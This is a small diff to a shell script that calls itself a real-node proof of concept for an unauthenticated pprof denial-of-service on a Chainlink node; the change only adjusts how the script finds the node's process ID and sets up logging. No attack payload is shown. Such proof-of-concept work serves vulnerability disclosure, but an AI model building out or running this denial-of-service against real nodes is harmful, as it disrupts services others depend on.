@@ -18,7 +18,7 @@ exec > >(tee -a "$OUT_DIR/attack.log") 2>&1
 
 PLUGIN="$(cat "$OUT_DIR/plugin-name.txt" 2>/dev/null | awk '{print $1}')"
 PLUGIN="${PLUGIN:-evm-11155111}"
-NODE_PID="$(pgrep -f '^chainlink node start' | head -1)"
+NODE_PID="$(pgrep -f 'chainlink.*node start' | head -1)"
 
 echo "=================================================================="
 echo " SOR-2KVJZ3 real-node PoC — unauthenticated LOOP pprof DoS"
